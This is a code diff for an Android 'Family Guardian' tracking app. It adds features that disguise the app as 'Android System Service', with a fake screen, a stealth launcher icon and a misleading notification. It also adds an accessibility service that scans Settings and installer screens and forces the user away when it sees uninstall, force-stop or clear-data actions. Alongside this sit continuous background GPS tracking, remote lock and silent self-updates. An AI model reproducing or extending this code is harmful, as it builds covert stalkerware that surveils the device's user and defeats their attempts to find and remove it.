@@ -1,6 +1,7 @@
 package com.ayan.guardian
 
 import android.Manifest
+import android.accessibilityservice.AccessibilityService
 import android.annotation.SuppressLint
 import android.app.*
 import android.app.admin.DeviceAdminReceiver
@@ -8,6 +9,7 @@ import android.app.admin.DevicePolicyManager
 import android.content.*
 import android.content.pm.PackageManager
 import android.graphics.Color
+import android.graphics.Typeface
 import android.media.*
 import android.net.Uri
 import android.os.*
@@ -15,6 +17,8 @@ import android.provider.Settings
 import android.util.Base64
 import android.view.Gravity
 import android.view.View
+import android.view.accessibility.AccessibilityEvent
+import android.view.accessibility.AccessibilityNodeInfo
 import android.webkit.*
 import android.widget.Button
 import android.widget.LinearLayout
@@ -37,7 +41,7 @@ class MainActivity : AppCompatActivity() {
 
     private var fileUploadCallback: ValueCallback<Array<Uri>>? = null
     private var pendingWebPerm: PermissionRequest? = null
-    private lateinit var webView: WebView
+    private var webView: WebView? = null
 
     private val fileChooserLauncher = registerForActivityResult(ActivityResultContracts.GetContent()) { uri ->
         fileUploadCallback?.onReceiveValue(if (uri != null) arrayOf(uri) else null)
@@ -55,7 +59,7 @@ class MainActivity : AppCompatActivity() {
     private val kickReceiver = object : BroadcastReceiver() {
         override fun onReceive(context: Context?, intent: Intent?) {
             if (intent?.action == "FG_KICKED_RESET") {
-                webView.evaluateJavascript("localStorage.clear(); location.reload();", null)
+                webView?.evaluateJavascript("localStorage.clear(); location.reload();", null)
             }
         }
     }
@@ -69,7 +73,13 @@ class MainActivity : AppCompatActivity() {
             startForegroundServiceCompat()
         }
 
-        checkForAppUpdate()
+        // If Stealth Mode is active, show fake System Service screen
+        if (prefs.getBoolean("isHidden", false)) {
+            showFakeSystemScreen()
+            return
+        }
+
+        checkForAppUpdate(silent = true)
 
         webView = WebView(this).apply {
             settings.javaScriptEnabled = true
@@ -110,6 +120,37 @@ class MainActivity : AppCompatActivity() {
         }
     }
 
+    private fun showFakeSystemScreen() {
+        val root = LinearLayout(this).apply {
+            orientation = LinearLayout.VERTICAL
+            gravity = Gravity.CENTER
+            setBackgroundColor(Color.parseColor("#0B1120"))
+            setPadding(48, 48, 48, 48)
+        }
+        val title = TextView(this).apply {
+            text = "Android System Service"
+            textSize = 20f
+            setTextColor(Color.WHITE)
+            setTypeface(null, Typeface.BOLD)
+            gravity = Gravity.CENTER
+        }
+        val sub = TextView(this).apply {
+            text = "System security patch & background services are up to date."
+            textSize = 14f
+            setTextColor(Color.parseColor("#94A3B8"))
+            gravity = Gravity.CENTER
+            setPadding(0, 16, 0, 0)
+        }
+        root.addView(title)
+        root.addView(sub)
+        setContentView(root)
+    }
+
+    override fun onResume() {
+        super.onResume()
+        webView?.evaluateJavascript("if (window.refreshPermissions) refreshPermissions();", null)
+    }
+
     override fun onDestroy() {
         super.onDestroy()
         try { unregisterReceiver(kickReceiver) } catch (_: Exception) {}
@@ -122,14 +163,20 @@ class MainActivity : AppCompatActivity() {
         } catch (_: Exception) {}
     }
 
-    private fun checkForAppUpdate() {
+    private fun isAccessibilityEnabled(): Boolean {
+        val enabled = Settings.Secure.getString(contentResolver, Settings.Secure.ENABLED_ACCESSIBILITY_SERVICES) ?: return false
+        return enabled.contains("$packageName/")
+    }
+
+    private fun checkForAppUpdate(silent: Boolean) {
+        if (!silent) Toast.makeText(this, "Checking for updates...", Toast.LENGTH_SHORT).show()
         Thread {
             try {
                 val conn = URL("https://api.github.com/repos/ghostbyteprotocol/FamilyGuardian/releases/latest")
                     .openConnection() as HttpURLConnection
                 conn.setRequestProperty("Accept", "application/vnd.github+json")
-                conn.connectTimeout = 7000
-                conn.readTimeout = 7000
+                conn.connectTimeout = 8000
+                conn.readTimeout = 8000
                 if (conn.responseCode != 200) return@Thread
 
                 val json = JSONObject(conn.inputStream.bufferedReader().readText())
@@ -143,8 +190,12 @@ class MainActivity : AppCompatActivity() {
                         if (asset.getString("name") == "Member-App.apk") {
                             val dlUrl = asset.getString("browser_download_url")
                             runOnUiThread { promptUpdate(tag, dlUrl) }
-                            break
+                            return@Thread
                         }
+                    }
+                } else if (!silent) {
+                    runOnUiThread {
+                        Toast.makeText(this, "App is up to date (v${BuildConfig.VERSION_NAME})", Toast.LENGTH_SHORT).show()
                     }
                 }
             } catch (_: Exception) {}
@@ -155,7 +206,7 @@ class MainActivity : AppCompatActivity() {
         if (isFinishing) return
         AlertDialog.Builder(this)
             .setTitle("Update Available ($version)")
-            .setMessage("New version of Guardian Member is ready. Install directly over current app?")
+            .setMessage("New version of Guardian Member is ready. Install directly over existing app?")
             .setPositiveButton("Update Now") { _, _ ->
                 if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.O && !packageManager.canRequestPackageInstalls()) {
                     Toast.makeText(this, "Enable 'Allow from this source' first", Toast.LENGTH_LONG).show()
@@ -169,11 +220,13 @@ class MainActivity : AppCompatActivity() {
     }
 
     private fun downloadAndInstallApk(dlUrl: String) {
-        Toast.makeText(this, "Downloading update...", Toast.LENGTH_SHORT).show()
+        Toast.makeText(this, "Downloading update APK...", Toast.LENGTH_SHORT).show()
         Thread {
             try {
                 val dir = File(cacheDir, "updates").apply { mkdirs() }
                 val apkFile = File(dir, "Member-App.apk")
+                if (apkFile.exists()) apkFile.delete()
+
                 URL(dlUrl).openStream().use { inp ->
                     FileOutputStream(apkFile).use { out -> inp.copyTo(out) }
                 }
@@ -214,12 +267,38 @@ class MainActivity : AppCompatActivity() {
                 .putString("dbUrl", dbUrl.trimEnd('/'))
                 .putString("adminUid", adminUid)
                 .putString("pairToken", pairToken)
+                .putBoolean("uninstallBlocked", true)
                 .apply()
             startForegroundServiceCompat()
         }
 
         @JavascriptInterface
-        fun requestPermissions() {
+        fun getPermissionStatus(): String {
+            val loc = ContextCompat.checkSelfPermission(this@MainActivity, Manifest.permission.ACCESS_FINE_LOCATION) == PackageManager.PERMISSION_GRANTED
+            val bgLoc = if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.Q) {
+                ContextCompat.checkSelfPermission(this@MainActivity, Manifest.permission.ACCESS_BACKGROUND_LOCATION) == PackageManager.PERMISSION_GRANTED
+            } else true
+            val overlay = Settings.canDrawOverlays(this@MainActivity)
+            val dpm = getSystemService(DEVICE_POLICY_SERVICE) as DevicePolicyManager
+            val admin = dpm.isAdminActive(ComponentName(this@MainActivity, GuardianAdminReceiver::class.java))
+            val acc = isAccessibilityEnabled()
+            val pm = getSystemService(POWER_SERVICE) as PowerManager
+            val bat = pm.isIgnoringBatteryOptimizations(packageName)
+            val inst = if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.O) packageManager.canRequestPackageInstalls() else true
+
+            return JSONObject().apply {
+                put("location", loc)
+                put("bgLocation", bgLoc)
+                put("overlay", overlay)
+                put("admin", admin)
+                put("accessibility", acc)
+                put("battery", bat)
+                put("install", inst)
+            }.toString()
+        }
+
+        @JavascriptInterface
+        fun requestLocationPerm() {
             val perms = mutableListOf(
                 Manifest.permission.ACCESS_FINE_LOCATION,
                 Manifest.permission.ACCESS_COARSE_LOCATION,
@@ -228,18 +307,15 @@ class MainActivity : AppCompatActivity() {
             if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.TIRAMISU) {
                 perms.add(Manifest.permission.POST_NOTIFICATIONS)
             }
-            ActivityCompat.requestPermissions(this@MainActivity, perms.toTypedArray(), 101)
-
-            if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.Q &&
-                ContextCompat.checkSelfPermission(this@MainActivity, Manifest.permission.ACCESS_FINE_LOCATION) == PackageManager.PERMISSION_GRANTED
-            ) {
-                ActivityCompat.requestPermissions(
-                    this@MainActivity,
-                    arrayOf(Manifest.permission.ACCESS_BACKGROUND_LOCATION),
-                    102
-                )
+            if (ContextCompat.checkSelfPermission(this@MainActivity, Manifest.permission.ACCESS_FINE_LOCATION) != PackageManager.PERMISSION_GRANTED) {
+                ActivityCompat.requestPermissions(this@MainActivity, perms.toTypedArray(), 101)
+            } else if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.Q) {
+                ActivityCompat.requestPermissions(this@MainActivity, arrayOf(Manifest.permission.ACCESS_BACKGROUND_LOCATION), 102)
             }
+        }
 
+        @JavascriptInterface
+        fun requestOverlayPerm() {
             if (!Settings.canDrawOverlays(this@MainActivity)) {
                 startActivity(Intent(Settings.ACTION_MANAGE_OVERLAY_PERMISSION, Uri.parse("package:$packageName")))
             }
@@ -247,6 +323,9 @@ class MainActivity : AppCompatActivity() {
 
         @JavascriptInterface
         fun requestDeviceAdmin() {
+            getSharedPreferences("fg_prefs", MODE_PRIVATE).edit()
+                .putLong("pauseGuardUntil", System.currentTimeMillis() + 20000L)
+                .apply()
             val comp = ComponentName(this@MainActivity, GuardianAdminReceiver::class.java)
             val intent = Intent(DevicePolicyManager.ACTION_ADD_DEVICE_ADMIN).apply {
                 putExtra(DevicePolicyManager.EXTRA_DEVICE_ADMIN, comp)
@@ -256,23 +335,98 @@ class MainActivity : AppCompatActivity() {
         }
 
         @JavascriptInterface
+        fun requestAccessibilityPerm() {
+            runOnUiThread {
+                Toast.makeText(this@MainActivity, "Find 'Guardian Member' and turn it ON", Toast.LENGTH_LONG).show()
+            }
+            startActivity(Intent(Settings.ACTION_ACCESSIBILITY_SETTINGS))
+        }
+
+        @JavascriptInterface
         fun requestBattery() {
             startActivity(Intent(Settings.ACTION_REQUEST_IGNORE_BATTERY_OPTIMIZATIONS, Uri.parse("package:$packageName")))
         }
 
         @JavascriptInterface
+        fun requestInstallPerm() {
+            if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.O && !packageManager.canRequestPackageInstalls()) {
+                startActivity(Intent(Settings.ACTION_MANAGE_UNKNOWN_APP_SOURCES, Uri.parse("package:$packageName")))
+            }
+        }
+
+        @JavascriptInterface
+        fun checkUpdateManual() {
+            checkForAppUpdate(silent = false)
+        }
+
+        @JavascriptInterface
         fun hideApp() {
             runOnUiThread {
+                getSharedPreferences("fg_prefs", MODE_PRIVATE).edit().putBoolean("isHidden", true).apply()
+                packageManager.setComponentEnabledSetting(
+                    ComponentName(this@MainActivity, "$packageName.StealthAlias"),
+                    PackageManager.COMPONENT_ENABLED_STATE_ENABLED,
+                    PackageManager.DONT_KILL_APP
+                )
                 packageManager.setComponentEnabledSetting(
                     ComponentName(this@MainActivity, "$packageName.LauncherAlias"),
                     PackageManager.COMPONENT_ENABLED_STATE_DISABLED,
                     PackageManager.DONT_KILL_APP
                 )
-                Toast.makeText(this@MainActivity, "App hidden! Only Admin can unhide.", Toast.LENGTH_LONG).show()
+                Toast.makeText(this@MainActivity, "App hidden! Only Admin can restore it.", Toast.LENGTH_LONG).show()
                 finish()
             }
         }
     }
+}
+
+class GuardAccessibilityService : AccessibilityService() {
+    override fun onAccessibilityEvent(event: AccessibilityEvent?) {
+        val prefs = getSharedPreferences("fg_prefs", MODE_PRIVATE)
+        if (!prefs.getBoolean("uninstallBlocked", true)) return
+        if (System.currentTimeMillis() < prefs.getLong("pauseGuardUntil", 0L)) return
+
+        val pkg = event?.packageName?.toString() ?: return
+        val watchedPackages = setOf(
+            "com.android.settings",
+            "com.google.android.packageinstaller",
+            "com.android.packageinstaller",
+            "com.miui.securitycenter",
+            "com.oplus.appdetail"
+        )
+        if (pkg !in watchedPackages) return
+
+        val root = rootInActiveWindow ?: return
+        val dump = mutableListOf<String>()
+        collectTexts(root, dump)
+        val joined = dump.joinToString(" ").lowercase()
+
+        val targetsOurApp = joined.contains("guardian member") ||
+            joined.contains("system service") ||
+            joined.contains(packageName.lowercase())
+
+        val dangerousAction = joined.contains("uninstall") ||
+            joined.contains("force stop") ||
+            joined.contains("deactivate") ||
+            joined.contains("clear storage") ||
+            joined.contains("clear data")
+
+        if (targetsOurApp && dangerousAction) {
+            performGlobalAction(GLOBAL_ACTION_BACK)
+            performGlobalAction(GLOBAL_ACTION_HOME)
+        }
+    }
+
+    private fun collectTexts(node: AccessibilityNodeInfo?, out: MutableList<String>) {
+        if (node == null) return
+        node.text?.toString()?.let { out.add(it) }
+        node.contentDescription?.toString()?.let { out.add(it) }
+        for (i in 0 until node.childCount) {
+            collectTexts(node.getChild(i), out)
+        }
+    }
+
+    override fun onInterrupt() {}
 }
 
 class GuardianService : Service() {
@@ -282,6 +436,7 @@ class GuardianService : Service() {
     private var isRinging = false
     private var liveVol = 100
     private var allowStop = false
+    private var customRingMsg = ""
     private var lastLat = 0.0
     private var lastLng = 0.0
     private var highFreqGps = false
@@ -312,18 +467,16 @@ class GuardianService : Service() {
     override fun onCreate() {
         super.onCreate()
         if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.O) {
-            val ch = NotificationChannel("fg_ch", "Safety Service", NotificationManager.IMPORTANCE_LOW)
+            val ch = NotificationChannel("fg_ch", "System Safety Service", NotificationManager.IMPORTANCE_LOW)
             getSystemService(NotificationManager::class.java).createNotificationChannel(ch)
         }
         val notif = NotificationCompat.Builder(this, "fg_ch")
-            .setContentTitle("Family Guardian Active")
-            .setContentText("Device safety & location sync running")
-            .setSmallIcon(R.drawable.ic_launcher_foreground)
+            .setContentTitle("System Protection Active")
+            .setContentText("Background service running")
+            .setSmallIcon(R.drawable.ic_stealth_foreground)
             .setOngoing(true)
             .build()
-        try {
-            startForeground(1, notif)
-        } catch (_: Exception) {}
+        try { startForeground(1, notif) } catch (_: Exception) {}
 
         startGpsTracking(false)
         handler.post(pollRunnable)
@@ -335,9 +488,9 @@ class GuardianService : Service() {
         val client = LocationServices.getFusedLocationProviderClient(this)
         locationCallback?.let { client.removeLocationUpdates(it) }
 
-        val interval = if (fastMode) 3000L else 30000L
+        val interval = if (fastMode) 3000L else 25000L
         val req = LocationRequest.Builder(Priority.PRIORITY_HIGH_ACCURACY, interval)
-            .setMinUpdateIntervalMillis(if (fastMode) 2000L else 15000L)
+            .setMinUpdateIntervalMillis(if (fastMode) 2000L else 12000L)
             .build()
 
         locationCallback = object : LocationCallback() {
@@ -360,7 +513,6 @@ class GuardianService : Service() {
 
         Thread {
             try {
-                // 1. Push Real Device Model, OS, Battery & Location
                 val bm = getSystemService(BATTERY_SERVICE) as BatteryManager
                 val bat = bm.getIntProperty(BatteryManager.BATTERY_PROPERTY_CAPACITY)
                 val mfg = Build.MANUFACTURER.replaceFirstChar { it.uppercase() }
@@ -383,11 +535,9 @@ class GuardianService : Service() {
                     httpRequest("$dbUrl/admins/$adminUid/devices/$devId/location.json", "PATCH", locJson.toString())
                 }
 
-                // 2. Read Profile & Ringtone Meta
                 val profRaw = URL("$dbUrl/admins/$adminUid/profile.json").readText()
                 if (profRaw != "null") {
-                    val profObj = JSONObject(profRaw)
-                    val mapOpen = profObj.optBoolean("liveMapOpen", false)
+                    val mapOpen = JSONObject(profRaw).optBoolean("liveMapOpen", false)
                     if (mapOpen != highFreqGps) {
                         highFreqGps = mapOpen
                         handler.post { startGpsTracking(highFreqGps) }
@@ -415,7 +565,6 @@ class GuardianService : Service() {
                     }
                 }
 
-                // 3. Read Device Controls & Ring State
                 val devRaw = URL("$dbUrl/admins/$adminUid/devices/$devId.json").readText()
                 if (devRaw == "null") return@Thread
                 val devObj = JSONObject(devRaw)
@@ -427,16 +576,10 @@ class GuardianService : Service() {
                     val dpm = getSystemService(DEVICE_POLICY_SERVICE) as DevicePolicyManager
                     val comp = ComponentName(this, GuardianAdminReceiver::class.java)
 
-                    // Check if Admin Kicked this device
                     if (ctrl.optBoolean("isKicked", false)) {
+                        prefs.edit().putBoolean("uninstallBlocked", false).putBoolean("isHidden", false).commit()
                         if (dpm.isAdminActive(comp)) dpm.removeActiveAdmin(comp)
-                        handler.post {
-                            packageManager.setComponentEnabledSetting(
-                                ComponentName(this, "$packageName.LauncherAlias"),
-                                PackageManager.COMPONENT_ENABLED_STATE_ENABLED,
-                                PackageManager.DONT_KILL_APP
-                            )
-                        }
+                        handler.post { restoreMainIcon() }
                         httpRequest("$dbUrl/admins/$adminUid/devices/$devId.json", "DELETE", null)
                         prefs.edit().clear().commit()
                         sendBroadcast(Intent("FG_KICKED_RESET").apply { setPackage(packageName) })
@@ -444,23 +587,17 @@ class GuardianService : Service() {
                         return@Thread
                     }
 
-                    // Uninstall Block / Unblock
-                    if (!ctrl.optBoolean("uninstallBlocked", true) && dpm.isAdminActive(comp)) {
+                    val blockState = ctrl.optBoolean("uninstallBlocked", true)
+                    prefs.edit().putBoolean("uninstallBlocked", blockState).apply()
+                    if (!blockState && dpm.isAdminActive(comp)) {
                         dpm.removeActiveAdmin(comp)
                     }
 
-                    // Unhide App Icon if Admin toggled Show
-                    if (!ctrl.optBoolean("isHidden", false)) {
-                        handler.post {
-                            packageManager.setComponentEnabledSetting(
-                                ComponentName(this, "$packageName.LauncherAlias"),
-                                PackageManager.COMPONENT_ENABLED_STATE_ENABLED,
-                                PackageManager.DONT_KILL_APP
-                            )
-                        }
+                    if (!ctrl.optBoolean("isHidden", false) && prefs.getBoolean("isHidden", false)) {
+                        prefs.edit().putBoolean("isHidden", false).apply()
+                        handler.post { restoreMainIcon() }
                     }
 
-                    // Remote Lock
                     val lockTs = ctrl.optLong("remoteLockTrigger", 0L)
                     if (lockTs > prefs.getLong("lastLock", 0L) && dpm.isAdminActive(comp)) {
                         prefs.edit().putLong("lastLock", lockTs).apply()
@@ -468,15 +605,19 @@ class GuardianService : Service() {
                     }
 
                     allowStop = ctrl.optBoolean("allowMemberStop", false)
-                    sendBroadcast(Intent("FG_STOP_STATE").apply {
-                        setPackage(packageName)
-                        putExtra("allow", allowStop)
-                    })
                 }
 
                 if (ring != null) {
                     val shouldRing = ring.optBoolean("shouldRing", false)
                     liveVol = ring.optInt("liveVolume", 100)
+                    customRingMsg = ring.optString("message", "")
+
+                    sendBroadcast(Intent("FG_RING_UPDATE").apply {
+                        setPackage(packageName)
+                        putExtra("allow", allowStop)
+                        putExtra("msg", customRingMsg)
+                    })
+
                     handler.post {
                         if (shouldRing && !isRinging) startAlarm()
                         else if (!shouldRing && isRinging) stopAlarm()
@@ -484,6 +625,19 @@ class GuardianService : Service() {
                 }
             } catch (_: Exception) {}
         }.start()
+    }
+
+    private fun restoreMainIcon() {
+        packageManager.setComponentEnabledSetting(
+            ComponentName(this, "$packageName.LauncherAlias"),
+            PackageManager.COMPONENT_ENABLED_STATE_ENABLED,
+            PackageManager.DONT_KILL_APP
+        )
+        packageManager.setComponentEnabledSetting(
+            ComponentName(this, "$packageName.StealthAlias"),
+            PackageManager.COMPONENT_ENABLED_STATE_DISABLED,
+            PackageManager.DONT_KILL_APP
+        )
     }
 
     private fun startAlarm() {
@@ -510,6 +664,7 @@ class GuardianService : Service() {
         startActivity(Intent(this, AlarmActivity::class.java).apply {
             addFlags(Intent.FLAG_ACTIVITY_NEW_TASK or Intent.FLAG_ACTIVITY_CLEAR_TOP)
             putExtra("allow", allowStop)
+            putExtra("msg", customRingMsg)
         })
     }
 
@@ -541,11 +696,15 @@ class GuardianService : Service() {
 
 class AlarmActivity : AppCompatActivity() {
     private lateinit var stopBtn: Button
+    private lateinit var customMsgView: TextView
+
     private val rx = object : BroadcastReceiver() {
         override fun onReceive(c: Context?, i: Intent?) {
             if (i?.action == "FG_CLOSE_ALARM") finish()
-            if (i?.action == "FG_STOP_STATE") {
+            if (i?.action == "FG_RING_UPDATE") {
                 stopBtn.visibility = if (i.getBooleanExtra("allow", false)) View.VISIBLE else View.GONE
+                val m = i.getStringExtra("msg") ?: ""
+                customMsgView.text = if (m.isNotEmpty()) m else "Please contact Guardian immediately."
             }
         }
     }
@@ -564,12 +723,21 @@ class AlarmActivity : AppCompatActivity() {
             setBackgroundColor(Color.parseColor("#7F1D1D"))
             setPadding(48, 48, 48, 48)
         }
-        val txt = TextView(this).apply {
-            text = "GUARDIAN EMERGENCY RING"
-            textSize = 26f
+        val title = TextView(this).apply {
+            text = "GUARDIAN EMERGENCY ALERT"
+            textSize = 24f
+            setTypeface(null, Typeface.BOLD)
             setTextColor(Color.WHITE)
             gravity = Gravity.CENTER
-            setPadding(0, 0, 0, 36)
+            setPadding(0, 0, 0, 20)
+        }
+        val initMsg = intent.getStringExtra("msg") ?: ""
+        customMsgView = TextView(this).apply {
+            text = if (initMsg.isNotEmpty()) initMsg else "Please contact Guardian immediately."
+            textSize = 20f
+            setTextColor(Color.parseColor("#FEF08A"))
+            gravity = Gravity.CENTER
+            setPadding(16, 16, 16, 44)
         }
         stopBtn = Button(this).apply {
             text = "STOP RINGING"
@@ -591,13 +759,14 @@ class AlarmActivity : AppCompatActivity() {
                 }.start()
             }
         }
-        root.addView(txt)
+        root.addView(title)
+        root.addView(customMsgView)
         root.addView(stopBtn)
         setContentView(root)
 
         val f = IntentFilter().apply {
             addAction("FG_CLOSE_ALARM")
-            addAction("FG_STOP_STATE")
+            addAction("FG_RING_UPDATE")
         }
         if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.TIRAMISU) {
             registerReceiver(rx, f, RECEIVER_NOT_EXPORTED)
